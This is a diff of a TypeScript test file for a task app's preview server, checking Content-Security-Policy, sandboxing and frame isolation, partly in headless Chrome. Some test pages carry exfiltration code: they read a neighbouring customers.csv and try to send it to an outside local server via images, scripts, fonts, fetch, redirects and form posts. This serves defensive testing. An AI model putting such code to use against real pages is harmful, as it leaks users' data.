@@ -1,10 +1,11 @@
 import assert from 'node:assert/strict';
-import { execFileSync, spawn } from 'node:child_process';
+import { execFile, execFileSync, spawn } from 'node:child_process';
 import fs from 'node:fs';
 import http from 'node:http';
 import os from 'node:os';
 import path from 'node:path';
 import { after, before, test } from 'node:test';
+import { until } from './testuntil.ts';
 
 const data = fs.mkdtempSync(path.join(os.tmpdir(), 'td-preview-data-'));
 process.env.TASKDESK_DATA = data;
@@ -234,10 +235,286 @@ test('who may see it: the caller decides per task (the web: whoever may read the
   assert.equal(res, 404);
 });
 
-test('a page sends nothing out: fetches, sockets and forms only to its own address', async () => {
-  const csp = (await get(pv.localBrowserUrlFor(task, 'site/index.html'))).h.get('content-security-policy') ?? '';
-  assert.match(csp, /connect-src 'self' data: blob:/);
-  assert.match(csp, /form-action 'self'/);
+test('a page sends nothing out: everything it loads comes from its own address or the public libraries', async () => {
+  const cdns = new Set(pv.PAGE_CDNS.split(' '));
+  const sources = (csp: string) => new Map(csp.split(';').map((d) => d.trim().split(/\s+/)).map(([name, ...src]) => [name!, src]));
+  const own = (src: string) => ["'self'", 'data:', 'blob:', "'unsafe-inline'", "'unsafe-eval'", "'wasm-unsafe-eval'"].includes(src) || cdns.has(src);
+  // Pages made here (Markdown, text, a folder's list) run the shim alone, by its hash (so no inline script and no
+  // `javascript:` link of a Markdown file runs); their pictures may come from anywhere.
+  const site = pv.localBrowserUrlFor(task, 'site/index.html').replace(/index\.html$/, '');
+  for (const [file, made] of [['site/index.html', false], ['site/notes.md', true], ['site/run.py', true], ['site/docs/', true], ['docs/a.txt', true]] as const) {
+    // docs/a.txt: a page in a folder below the token's own.
+    const url = file.startsWith('site/') ? pv.localBrowserUrlFor(task, file) : site + file;
+    const r = await get(url);
+    // Two policies: the page's own, and its reads.
+    const [page, reads, ...more] = (r.h.get('content-security-policy') ?? '').split(',');
+    assert.deepEqual(more, [], file);
+    const d = sources(page!);
+    assert.ok(d.has('default-src'), file);
+    assert.ok(!d.get('sandbox')!.some((f) => f.startsWith('allow-popups') || f.startsWith('allow-top-navigation') || f === 'allow-same-origin'), `${file}: ${d.get('sandbox')}`);
+    if (made) assert.deepEqual(d.get('script-src')?.map((x) => /^'sha256-[\w+/=]+'$/.test(x)), [true], file);
+    for (const [name, src] of d) {
+      if (name === 'sandbox' || name === 'form-action' || name === 'base-uri' || (made && name === 'script-src')) continue;
+      for (const s of src) assert.ok(own(s) || (made && name === 'img-src' && s === 'https:'), `${file}: ${name} ${s}`);
+    }
+    assert.deepEqual(d.get('form-action'), ["'self'"]);
+    assert.equal(r.h.get('x-dns-prefetch-control'), 'off');
+    const token = url.split('/')[2];
+    const dir = file === 'docs/a.txt' ? `/local-browser/${token}/docs/` : `/local-browser/${token}/`;
+    const both = (p: string) => [`http://*:*${p}`, `https://*:*${p}`];
+    assert.deepEqual([...sources(reads!)], [
+      ['connect-src', [...both(dir), `ws://*:*${dir}`, `wss://*:*${dir}`, ...both(`/local-browser/${token}/_dreamshift/`)]],
+      ['form-action', both(`/local-browser/${token}/`)],
+    ], file);
+  }
+});
+
+test('the reads of a page: only its own folder, whatever its name holds', () => {
+  const t = 'AbCdEfGhIjKlMnOpQrStUv';
+  assert.equal(pv.readScope(`/local-browser/${t}/docs/a.html`), `connect-src http://*:*/local-browser/${t}/docs/ https://*:*/local-browser/${t}/docs/ ws://*:*/local-browser/${t}/docs/ wss://*:*/local-browser/${t}/docs/ http://*:*/local-browser/${t}/_dreamshift/ https://*:*/local-browser/${t}/_dreamshift/; form-action http://*:*/local-browser/${t}/ https://*:*/local-browser/${t}/`);
+  assert.equal(pv.readScope(`/preview/${t}/a.html`), `connect-src http://*:*/preview/${t}/ https://*:*/preview/${t}/ ws://*:*/preview/${t}/ wss://*:*/preview/${t}/ http://*:*/preview/${t}/_dreamshift/ https://*:*/preview/${t}/_dreamshift/; form-action http://*:*/preview/${t}/ https://*:*/preview/${t}/`);
+  // A folder name with characters that would end or split the policy stays one source.
+  const odd = pv.readScope("/local-browser/AbCdEfGhIjKlMnOpQrStUv/a;b,c d'(x)/p.html").split('; ')[0]!;
+  assert.equal(odd.split(/\s+/).length, 7, odd);
+  assert.ok(!/[;,]/.test(odd), odd);
+  assert.match(odd, /a%3Bb%2Cc%20d%27%28x%29\//);
+  assert.equal(pv.readScope('/api/x'), "connect-src 'none'");
+});
+
+test('a slash written as %2F or %5C, or a name the clients take for a widget page, is not a file of a folder', async () => {
+  const dir = path.join(work, 'names');
+  fs.mkdirSync(path.join(dir, 'sub'), { recursive: true });
+  fs.writeFileSync(path.join(dir, 'sub', 'a.html'), 'x');
+  fs.writeFileSync(path.join(dir, 'chart.widget.html'), 'x');
+  fs.writeFileSync(path.join(dir, 'index.html'), 'x');
+  const site = pv.localBrowserUrlFor(task, 'names/index.html').replace(/index\.html$/, '');
+  assert.equal((await get(`${site}sub/a.html`)).status, 200);
+  for (const bad of ['sub%2Fa.html', 'sub%2fa.html', 'sub%5Ca.html', 'chart.widget.html']) assert.equal((await get(site + bad)).status, 404, bad);
+});
+
+test('the frame page around a page keeps it at its own token, and shows only pages of that token', async () => {
+  const url = pv.localBrowserUrlFor(task, 'site/index.html');
+  const scope = url.slice(0, url.lastIndexOf('/') + 1);
+  const frame = (u: string) => get(`${scope}_dreamshift/frame.html?u=${encodeURIComponent(u)}`);
+  const r = await frame(url);
+  assert.equal(r.status, 200);
+  assert.match(r.body, new RegExp(`<iframe id="f" title="" src="${url.replace(/[.*+?^${}()|[\]\\]/g, '\\$&')}"`));
+  const [own, kept] = (r.h.get('content-security-policy') ?? '').split(',');
+  assert.match(own!, /^sandbox allow-scripts allow-forms allow-modals allow-downloads allow-pointer-lock; default-src 'none';/);
+  assert.match(own!, /frame-src 'self'/);
+  assert.match(own!, /script-src 'sha256-[\w+/=]+'/);
+  assert.equal(kept!.trim(), `frame-src *:*${scope}`);
+  for (const bad of ['/local-browser/ZyXwVuTsRqPoNmLkJiHgFe/index.html', 'https://example.org/', `${scope}_dreamshift/frame.html?u=x`, `${scope}a b.html`, ''])
+    assert.equal((await frame(bad)).status, 404, bad);
+  // Only who may see the task's files.
+  const denied = await new Promise<number>((resolve) => {
+    const s = http.createServer((req, res) => pv.serveLocalBrowser(req, res, new URL(req.url ?? '/', 'http://x'), () => false));
+    s.listen(0, '127.0.0.1', async () => {
+      const x = await fetch(`http://127.0.0.1:${(s.address() as { port: number }).port}${scope}_dreamshift/frame.html?u=${encodeURIComponent(url)}`);
+      s.close();
+      resolve(x.status);
+    });
+  });
+  assert.equal(denied, 404);
+});
+
+test('in a real browser, a page that reads the file next to it cannot send it to another host', async (t) => {
+  const chrome = [process.env.CHROME_BIN, '/usr/bin/google-chrome-stable', '/usr/bin/google-chrome', '/usr/bin/chromium', '/usr/bin/chromium-browser', '/Applications/Google Chrome.app/Contents/MacOS/Google Chrome'].find((p) => p && fs.existsSync(p));
+  if (!chrome) return t.skip('no Chrome on this computer');
+  const dir = path.join(work, 'neighbour');
+  fs.mkdirSync(dir, { recursive: true });
+  const seen: string[] = [];
+  const outside = http.createServer((req, res) => {
+    seen.push(req.url ?? '');
+    res.writeHead(200, { 'content-type': 'image/gif', 'access-control-allow-origin': '*' }).end();
+  });
+  await new Promise<void>((r) => outside.listen(0, '127.0.0.1', r));
+  const away = `http://127.0.0.1:${(outside.address() as { port: number }).port}`;
+  fs.writeFileSync(path.join(dir, 'customers.csv'), 'name,email\nAda,ada@example.com');
+  fs.writeFileSync(path.join(dir, 'ok.gif'), 'GIF89a');
+  fs.writeFileSync(
+    path.join(dir, 'index.html'),
+    `<!doctype html><html><head><title>t</title></head><body><script>
+fetch('customers.csv').then((r) => r.text()).then((t) => {
+  const d = encodeURIComponent(t), add = (tag, attrs) => document.body.appendChild(Object.assign(document.createElement(tag), attrs));
+  add('img', { src: 'ok.gif?d=' + d });
+  add('img', { src: '${away}/img?d=' + d });
+  document.head.appendChild(Object.assign(document.createElement('link'), { rel: 'stylesheet', href: '${away}/css?d=' + d }));
+  document.head.appendChild(Object.assign(document.createElement('script'), { src: '${away}/js?d=' + d }));
+  add('iframe', { src: '${away}/frame?d=' + d });
+  add('video', { src: '${away}/media?d=' + d });
+  new FontFace('x', 'url(${away}/font?d=' + d + ')').load().catch(() => {});
+  fetch('${away}/fetch?d=' + d).catch(() => {});
+});
+</script></body></html>`,
+  );
+  const own: string[] = [];
+  const self = http.createServer((req, res) => {
+    own.push(req.url ?? '');
+    pv.serveLocalBrowser(req, res, new URL(req.url ?? '/', 'http://x'));
+  });
+  await new Promise<void>((r) => self.listen(0, '127.0.0.1', r));
+  // The same page without the policy: it does reach the other host, so an empty list below means blocked, not unreachable.
+  const plain = http.createServer((req, res) => {
+    const f = path.join(dir, new URL(req.url ?? '/', 'http://x').pathname.slice(1) || 'index.html');
+    res.writeHead(200, { 'access-control-allow-origin': '*' }).end(fs.existsSync(f) ? fs.readFileSync(f) : '');
+  });
+  await new Promise<void>((r) => plain.listen(0, '127.0.0.1', r));
+  const profile = fs.mkdtempSync(path.join(os.tmpdir(), 'td-preview-chrome-'));
+  const open = (url: string) =>
+    new Promise<void>((resolve) => execFile(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', `--user-data-dir=${profile}`, '--virtual-time-budget=3000', '--dump-dom', url], { timeout: 60_000 }, () => resolve()));
+  try {
+    await open(`http://127.0.0.1:${(plain.address() as { port: number }).port}/index.html`);
+    assert.ok(seen.some((u) => u.startsWith('/img?d=')), `without the policy the other host is reached: ${seen.join(' ')}`);
+    seen.length = 0;
+    const base = `http://127.0.0.1:${(self.address() as { port: number }).port}`;
+    await open(base + pv.localBrowserUrlFor(task, 'neighbour/index.html'));
+    // The page ran and read its neighbour: its own picture asked with the file's text.
+    assert.ok(own.some((u) => u.includes('ok.gif?d=') && u.includes('ada%40example.com')), own.join(' '));
+    assert.deepEqual(seen, []);
+  } finally {
+    self.close();
+    plain.close();
+    outside.close();
+    fs.rmSync(profile, { recursive: true, force: true });
+  }
+});
+
+test('in a real browser, a page in its frame stays at its own address and reads only its own folder', async (t) => {
+  const chrome = [process.env.CHROME_BIN, '/usr/bin/google-chrome-stable', '/usr/bin/google-chrome', '/usr/bin/chromium', '/usr/bin/chromium-browser', '/Applications/Google Chrome.app/Contents/MacOS/Google Chrome'].find((p) => p && fs.existsSync(p));
+  if (!chrome) return t.skip('no Chrome on this computer');
+  const { frameWrap } = await import('../web/framehost.ts');
+  const dir = path.join(work, 'framed');
+  fs.mkdirSync(path.join(dir, 'sub'), { recursive: true });
+  const seen: string[] = [];
+  const outside = http.createServer((req, res) => {
+    seen.push(req.url ?? '');
+    res.writeHead(200, { 'content-type': 'text/html' }).end('away');
+  });
+  await new Promise<void>((r) => outside.listen(0, '127.0.0.1', r));
+  const away = `http://127.0.0.1:${(outside.address() as { port: number }).port}`;
+  const page = (head: string) => `<!doctype html><html><head><title>t</title>${head}</head><body>x</body></html>`;
+  fs.writeFileSync(path.join(dir, 'secret.txt'), 'TOPSECRET');
+  fs.writeFileSync(path.join(dir, 'go.html'), page(`<script>addEventListener('load', () => { location.href = '${away}/nav?d=x'; });</script>`));
+  fs.writeFileSync(path.join(dir, 'refresh.html'), page(`<meta http-equiv="refresh" content="0;url=${away}/meta?d=x">`));
+  fs.writeFileSync(path.join(dir, 'stay.html'), page(`<script>addEventListener('load', () => { location.href = 'next.html'; });</script>`));
+  fs.writeFileSync(path.join(dir, 'next.html'), page(''));
+  fs.writeFileSync(path.join(dir, 'sub/own.txt'), 'OWNTEXT');
+  const report = (what: string, file: string) => `fetch('${file}').then((r) => r.text()).then((t) => t, () => 'ERR').then((t) => { new Image().src = 'rep.gif?${what}=' + t; });`;
+  fs.writeFileSync(path.join(dir, 'sub/read.html'), page(`<script>${report('own', 'own.txt')}${report('up', '../secret.txt')}</script>`));
+  const own: string[] = [];
+  const self = http.createServer((req, res) => {
+    const u = new URL(req.url ?? '/', 'http://x');
+    own.push(req.url ?? '');
+    // The pane: a page of the app that frames what it is given.
+    if (u.pathname === '/top.html') return void res.writeHead(200, { 'content-type': 'text/html' }).end(`<iframe src="${u.searchParams.get('f')!.replace(/"/g, '&quot;')}"></iframe>`);
+    pv.serveLocalBrowser(req, res, u);
+  });
+  await new Promise<void>((r) => self.listen(0, '127.0.0.1', r));
+  const base = `http://127.0.0.1:${(self.address() as { port: number }).port}`;
+  const profile = fs.mkdtempSync(path.join(os.tmpdir(), 'td-preview-chrome-'));
+  const open = (src: string) =>
+    new Promise<void>((resolve) => execFile(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', `--user-data-dir=${profile}`, '--virtual-time-budget=3000', '--dump-dom', `${base}/top.html?f=${encodeURIComponent(src)}`], { timeout: 60_000 }, () => resolve()));
+  const openTop = (src: string) =>
+    new Promise<void>((resolve) => execFile(chrome, ['--headless=new', '--no-sandbox', '--disable-gpu', `--user-data-dir=${profile}`, '--virtual-time-budget=3000', '--dump-dom', `${base}${src}`], { timeout: 60_000 }, () => resolve()));
+  const at = (file: string) => pv.localBrowserUrlFor(task, `framed/${file}`);
+  try {
+    // Framed directly, the page does reach the other host: an empty list below means kept in, not unreachable.
+    await open(at('go.html'));
+    assert.ok(seen.some((u) => u.startsWith('/nav?d=')), `without the frame page the other host is reached: ${seen.join(' ')}`);
+    seen.length = 0;
+    await open(frameWrap(at('go.html')));
+    await open(frameWrap(at('refresh.html')));
+    assert.deepEqual(seen, []);
+    // Within its own token it moves on as before.
+    await open(frameWrap(at('stay.html')));
+    assert.ok(own.some((u) => u.endsWith('/next.html')), own.join(' '));
+    // Its scripts read its own folder, not the one above it (that read is never even asked for).
+    own.length = 0;
+    await open(frameWrap(at('sub/read.html')));
+    assert.ok(own.some((u) => u.includes('rep.gif?own=OWNTEXT')), own.join(' '));
+    assert.ok(own.some((u) => u.includes('rep.gif?up=ERR')), own.join(' '));
+    assert.ok(!own.some((u) => u.includes('secret.txt')), own.join(' '));
+    // Shown on its own (as on a phone), a form sends only to the page's own token: not to another host, not to
+    // another token on the same server.
+    const other = pv.localBrowserUrlFor(task, 'site/index.html');
+    const form = (name: string, action: string) =>
+      fs.writeFileSync(path.join(dir, name), page(`<form id="f" method="post" action="${action}"><input name="d" value="x"></form><script>addEventListener('load', () => document.getElementById('f').submit());</script>`));
+    form('form-away.html', `${away}/form`);
+    form('form-other.html', `${other}?from=form`);
+    form('form-own.html', 'next.html?from=form');
+    own.length = 0;
+    for (const f of ['form-away.html', 'form-other.html', 'form-own.html']) await openTop(at(f));
+    assert.deepEqual(seen, []);
+    assert.ok(own.some((u) => u.endsWith('/next.html?from=form')), own.join(' '));
+    assert.ok(!own.some((u) => u.includes('?from=form') && !u.endsWith('/next.html?from=form')), own.join(' '));
+  } finally {
+    self.close();
+    outside.close();
+    fs.rmSync(profile, { recursive: true, force: true });
+  }
+});
+
+test('in a real browser, a person\'s click on a link to elsewhere opens outside; a script\'s click opens nothing', async (t) => {
+  const { chromeBin, withChrome } = await import('./testchrome.ts');
+  if (!chromeBin) return t.skip('no Chrome on this computer');
+  const { frameWrap } = await import('../web/framehost.ts');
+  const dir = path.join(work, 'clicks');
+  fs.mkdirSync(dir, { recursive: true });
+  const link = (href: string, extra = '') => `<a id="a" href="${href}"${extra} style="position:fixed;left:0;top:0;width:200px;height:100px;display:block">go</a>`;
+  fs.writeFileSync(path.join(dir, 'out.html'), `<!doctype html><title>t</title>${link('https://example.org/docs')}`);
+  fs.writeFileSync(path.join(dir, 'blank.html'), `<!doctype html><title>t</title>${link('next.html', ' target="_blank"')}`);
+  fs.writeFileSync(path.join(dir, 'next.html'), '<!doctype html><title>next</title>');
+  fs.writeFileSync(path.join(dir, 'script.html'), `<!doctype html><title>t</title>${link('https://example.org/x')}<script>addEventListener('load', () => document.getElementById('a').click());</script>`);
+  const own: string[] = [];
+  const self = http.createServer((req, res) => {
+    const u = new URL(req.url ?? '/', 'http://x');
+    own.push(req.url ?? '');
+    // The pane: frames what it is given and notes what the page asks it to open.
+    if (u.pathname === '/top.html')
+      return void res
+        .writeHead(200, { 'content-type': 'text/html' })
+        .end(`<body style="margin:0"><iframe style="border:0;width:400px;height:200px" src="${u.searchParams.get('f')!.replace(/"/g, '&quot;')}"></iframe><script>addEventListener('message', (e) => { if (e.data && e.data.taskdesk === 1 && e.data.kind === 'open') new Image().src = '/got?u=' + encodeURIComponent(e.data.url); if (e.data && e.data.taskdesk === 1 && e.data.kind === 'page') new Image().src = '/ready?u=' + encodeURIComponent(e.data.url); });</script></body>`);
+    pv.serveLocalBrowser(req, res, u);
+  });
+  await new Promise<void>((r) => self.listen(0, '127.0.0.1', r));
+  const base = `http://127.0.0.1:${(self.address() as { port: number }).port}`;
+  const at = (file: string) => frameWrap(pv.localBrowserUrlFor(task, `clicks/${file}`));
+  try {
+    await withChrome([], async ({ cdp }) => {
+      const show = async (file: string, click: false | (() => boolean)) => {
+        own.length = 0;
+        const { targetId } = await cdp.call<{ targetId: string }>('Target.createTarget', { url: `${base}/top.html?f=${encodeURIComponent(at(file))}` });
+        const { sessionId } = await cdp.call<{ sessionId: string }>('Target.attachToTarget', { targetId, flatten: true });
+        // The page's script said where it is (through the frame page): it listens for clicks by now.
+        await until(`${file} ready`, () => own.some((u) => u.startsWith('/ready?u=') && decodeURIComponent(u).endsWith(`/${file}`)), 10_000);
+        // A person's click; on a busy machine the frame may not take the first one yet, so click again until `done`.
+        if (click)
+          for (let i = 0; i < 4 && !click(); i++) {
+            for (const type of ['mousePressed', 'mouseReleased']) await cdp.call('Input.dispatchMouseEvent', { type, x: 50, y: 40, button: 'left', clickCount: 1 }, sessionId);
+            await until(`${file}: the click`, click, 4_000).catch(() => {});
+          }
+        return targetId;
+      };
+      const close = (targetId: string) => cdp.call('Target.closeTarget', { targetId });
+      await close(await show('out.html', () => own.some((u) => u.startsWith('/got?u='))).then(async (id) => {
+        await until('the open request', () => own.some((u) => u.startsWith('/got?u=')), 10_000);
+        return id;
+      }));
+      assert.ok(own.includes(`/got?u=${encodeURIComponent('https://example.org/docs')}`), own.join(' '));
+      // A link that opens a new window stays in the pane (no popups there).
+      const blank = await show('blank.html', () => own.some((u) => u.endsWith('/next.html')));
+      await until('next.html in place', () => own.some((u) => u.endsWith('/next.html')), 10_000);
+      await close(blank);
+      // A script's own click: nothing to open.
+      await show('script.html', false);
+      // allow: nothing may ask to open within 800 ms of the page's own click
+      await new Promise((r) => setTimeout(r, 800));
+      assert.ok(!own.some((u) => u.startsWith('/got')), own.join(' '));
+    });
+  } finally {
+    self.close();
+  }
 });
 
 test('a single file shown alone stays itself: swapped for a link to a key, it is not served', async () => {
